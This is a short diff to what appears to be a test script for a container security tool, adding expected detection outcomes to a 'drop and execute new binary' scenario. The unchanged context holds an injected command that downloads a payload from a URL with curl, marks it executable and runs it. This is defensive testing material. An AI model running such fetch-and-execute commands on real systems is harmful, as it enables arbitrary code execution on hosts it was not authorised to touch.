@@ -12,4 +12,5 @@ attack() {
   inject "curl -s -o /tmp/payload ${PAYLOAD_URL} && chmod +x /tmp/payload && /tmp/payload --help"
 }
 
-run_scenario 4 "Drop and execute new binary" "Drop and execute new binary in container" attack
+run_scenario 4 "Drop and execute new binary" "Drop and execute new binary in container" attack \
+  KestrelFlagged KestrelIsolated KestrelEvidenceCollected KestrelTerminated
